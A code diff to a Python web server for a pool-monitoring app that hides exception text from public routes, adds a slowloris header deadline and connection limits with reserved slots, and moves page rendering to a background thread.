-            # bodies ({"chemical": 5}, {"measured": 5}) left 11 of 14 probes with
-            # no HTTP status. _s() turns those particular ones into ordinary
-            # 400s now; this is here for the next class nobody has thought of.
-            #
-            # 500 with the exception's own text: these routes are behind the
-            # session token and a signed-in identity, the reader is the operator,
-            # and a message they can quote is worth more than a tidy one. The
-            # traceback goes to the log, where it is of some use.
-            traceback.print_exc()
-            return self._json(500, {
-                "error": f"the server failed while handling that: "
-                         f"{type(e).__name__}: {e}. The traceback is in the log.",
-                "retry": False})
+            # A PUBLIC ROUTE GETS NO EXCEPTION TEXT. The reasoning below --
+            # "the reader is the operator" -- is true of the gated routes and
+            # false of the two anybody may call: {"template": [1]} posted to the
+            # calculator handed a stranger the TypeError's own words, which name
+            # the code's internals. The detail goes to the log either way.
+            if public_route:
+                traceback.print_exc()
+                return self._json(500, {"error": "the calculator could not handle "
+                                                 "that input", "retry": False})
+            return self._write_failed(e)
+
+    def _write_failed(self, e):
+        """The answer to a gated write that raised. See do_POST."""
+        if isinstance(e, locking.LockTimeout):
+            return self._json(409, {"error": str(e), "retry": True})
+        if isinstance(e, ValueError):
+            return self._json(409, {"error": str(e), "retry": False})
+        # AND EVERYTHING ELSE, because the two above were the two that had
+        # been THOUGHT OF. A write handler that raises anything else closed
+        # the socket with no status line, and the comment above explains
+        # exactly why that is the worst possible answer — the browser cannot
+        # tell it from the server going down. Measured: a sweep of type-confusion
+        # bodies ({"chemical": 5}, {"measured": 5}) left 11 of 14 probes with
+        # no HTTP status. _s() turns those particular ones into ordinary
+        # 400s now; this is here for the next class nobody has thought of.
+        #
+        # 500 with the exception's own text: these routes are behind the
+        # session token and a signed-in identity, the reader is the operator,
+        # and a message they can quote is worth more than a tidy one. The
+        # traceback goes to the log, where it is of some use.
+        traceback.print_exception(e)
+        return self._json(500, {
+            "error": f"the server failed while handling that: "
+                     f"{type(e).__name__}: {e}. The traceback is in the log.",
+            "retry": False})
 
     def _dispatch_write(self, route, data, cfg):
         if route == "/api/chemical":
@@ -3388,9 +4104,16 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         elif route == "/api/pool-shape":
             result, err = save_pool_shape(data, cfg, self.whoami())
         elif route == "/api/pool-shape/compute":
+            # ANSWERED HERE, NOT RENDERED. This fell through to the re-render
+            # at the bottom, so every anonymous calculator press -- 30 a minute
+            # per client, from anyone -- rebuilt BOTH pages from every CSV. It
+            # changes nothing a page shows; it is a pure function.
             result, err = compute_pool_shape(data, cfg)
+            return self._json(400 if err else 200, {"error": err} if err else result)
         elif route == "/api/notify-test":
             result, err = send_test_notification(data, cfg, self.whoami())
+        elif route == "/api/notify-pause":
+            result, err = pause_email(data, cfg, self.whoami())
         elif route == "/api/refresh":
             result, err = refresh_sources(data, cfg, self.whoami())
         elif route == "/api/credential":
@@ -3447,8 +4170,12 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             # carries its own timeout so the thread cannot be held for ever.
             from . import assistant
             answer, err = assistant.ask(_s(data.get("question")), cfg)
-            result = None if err else {"answer": answer,
-                                       "left": assistant.budget_left()}
+            # Nothing on either page depends on a question, and the render is
+            # the slow part of a write: answered now.
+            if err:
+                return self._json(400, {"error": err})
+            return self._json(200, {"answer": answer,
+                                    "left": assistant.budget_left()})
         elif route == "/api/lab-correction":
             result, err = save_correction(data, cfg, self.whoami())
         elif route == "/api/maintenance":
@@ -3475,22 +4202,153 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             return self._json(400, {"error": err})
 
         # Re-render so the reload the browser is about to do shows the change.
+        # ONLY the routes that reach here: every one of them writes something a
+        # page shows -- a CSV, config.toml, or at least a row in audit.csv,
+        # which the private build's audit panel renders. The ones that change
+        # nothing on a page (the calculator, the assistant, scenes, schedules)
+        # answer above and never get this far.
         # BOTH builds: the public page is derived from the same CSVs, and
         # rendering only the authenticated one leaves anonymous visitors looking
         # at figures that silently stopped updating the day this deployment
         # gained a public build.
         # A failed render must not lose the write that already succeeded.
-        try:
-            from . import render
-            render.build(public=True)
-            render.build()
-        except Exception as e:
-            result["render_error"] = str(e)
+        #
+        # ON THE RENDER THREAD, AND WAITED FOR. renderer.py renders a person's
+        # write at once and this waits for that render before answering,
+        # because the page reloads on the answer and a reload onto the previous
+        # render presents stale content as confirmation. Two writes at once
+        # share one render; a render that outlasts the wait is said, so the
+        # page does not reload onto the old one and call it done.
+        from . import renderer
+        covered, why = renderer.wait(renderer.request(urgent=True))
+        if why:
+            result["render_error"] = why
+        elif not covered:
+            result["render_pending"] = True
         return self._json(200, result)
+
+# HOW LONG ONE SOCKET OPERATION MAY BLOCK. StreamRequestHandler applies this to
+# the connection, so a client that opens a socket and sends nothing is dropped
+# after this rather than holding a thread for ever. The agent's command stream
+# is unaffected: the server WRITES a heartbeat every HEARTBEAT_S, well inside
+# it, and reads nothing after the request.
+Handler.timeout = 30
+
+# AND HOW LONG THE REQUEST LINE AND HEADERS MAY TAKE, ALL TOGETHER. A socket
+# timeout is per recv, so a client sending one header byte every 29 seconds
+# kept its thread -- and its connection slot -- indefinitely: slowloris. Every
+# peer is Caddy, so no per-address socket limit can tell those clients apart.
+# One reaper thread shuts down any connection whose headers are not complete
+# by this deadline; parse_request() takes it off the list. One thread, not a
+# timer per connection, because threads are what pids_limit counts.
+HEADER_DEADLINE_S = 10
+_header_due = {}
+_header_lock = threading.Lock()
+_reaper = []
+
+
+def _reap():
+    import socket as _socket
+    while True:
+        time.sleep(0.25)
+        now = time.monotonic()
+        with _header_lock:
+            late = [c for c, due in _header_due.items() if due < now]
+            for c in late:
+                del _header_due[c]
+        for c in late:
+            try:
+                c.shutdown(_socket.SHUT_RDWR)
+            except OSError:
+                pass
+
+
+def _watch_headers(conn):
+    with _header_lock:
+        if not _reaper:
+            t = threading.Thread(target=_reap, name="header-reaper", daemon=True)
+            t.start()
+            _reaper.append(t)
+        _header_due[conn] = time.monotonic() + HEADER_DEADLINE_S
+
+
+def _headers_done(conn):
+    with _header_lock:
+        _header_due.pop(conn, None)
+
+
+# How many connections may be served at once. Every connection is a thread, and
+# compose gives this container pids_limit 256: one client opening sockets in a
+# loop used to be able to spend all of them, after which nothing -- not the
+# agent, not the scheduler's own threads -- could start. Past the cap the
+# answer is a 503 written straight to the socket, without a thread.
+#
+# RESERVED_CONNECTIONS MORE are admitted ON PROBATION once the general pool is
+# full, and keep their place only if, once their headers are read, they are
+# the Pi's agent presenting a valid Bearer or a write carrying the session
+# token (Handler.may_use_reserve). Anything else on a reserved slot is 503. So
+# a flood of anonymous connections -- which the header deadline already ages
+# out -- cannot lock out the pool's own sampler or the button that switches a
+# heater off.
+MAX_CONNECTIONS = 64
+RESERVED_CONNECTIONS = 8
+_BUSY_BODY = b'{"error": "the server is busy", "retry": true}'
+_BUSY = (b"HTTP/1.1 503 Service Unavailable\r\n"
+         b"Content-Type: application/json\r\n"
+         b"Content-Length: " + str(len(_BUSY_BODY)).encode() + b"\r\n"
+         b"Retry-After: 5\r\nConnection: close\r\n\r\n" + _BUSY_BODY)
+
 
 class Server(socketserver.ThreadingTCPServer):
     allow_reuse_address = True
     daemon_threads = True
+
+    def __init__(self, *a, **kw):
+        self._slots = threading.BoundedSemaphore(MAX_CONNECTIONS)
+        self._reserve = threading.Semaphore(RESERVED_CONNECTIONS)
+        self._kind = {}
+        super().__init__(*a, **kw)
+
+    def process_request(self, request, client_address):
+        if self._slots.acquire(blocking=False):
+            kind = "general"
+        elif self._reserve.acquire(blocking=False):
+            kind = "reserve"
+        else:
+            try:
+                request.settimeout(2)
+                request.sendall(_BUSY)
+            except OSError:
+                pass
+            self.shutdown_request(request)
+            return
+        self._kind[id(request)] = kind
+        try:
+            super().process_request(request, client_address)
+        except BaseException:
+            self._release(request)
+            raise
+
+    def handle_error(self, request, client_address):
+        # A peer that went away -- including one the header reaper cut off --
+        # is the ordinary end of a connection, not a traceback for the log.
+        if isinstance(sys.exc_info()[1], (BrokenPipeError, ConnectionResetError,
+                                          TimeoutError)):
+            return
+        super().handle_error(request, client_address)
+
+    def _release(self, request):
+        kind = self._kind.pop(id(request), None)
+        if kind == "general":
+            self._slots.release()
+        elif kind == "reserve":
+            self._reserve.release()
+
+    def process_request_thread(self, request, client_address):
+        try:
+            super().process_request_thread(request, client_address)
+        finally:
+            self._release(request)
 
 STARTED = dt.datetime.now().isoformat(timespec="seconds")
 
@@ -3508,8 +4366,7 @@ def main():
     if missing:
         from . import render
         print(f"  rendering    {', '.join(missing)} (not in {site})")
-        for public in (True, False):
-            render.build(public=public)
+        render.build_all()
     with Server((HOST, PORT), Handler) as httpd:
         # The scheduler belongs to the SERVING process and to no other: a
         # render or a cron job starting its own would be a second scheduler
@@ -3517,6 +4374,10 @@ def main():
         # second server that cannot bind never gets as far as a thread.
         from . import schedule
         schedule.start()
+        # And the one thread that renders after a write -- renderer.py. Only
+        # here, in the serving process: anywhere else a write renders in place.
+        from . import renderer
+        renderer.start()
         print(f"  poolhound  http://{HOST}:{PORT}/")
         print(f"  schedule   every {schedule.TICK_S}s, in {config.DEPLOY_TZ}")
         print(f"  serving    {site}")
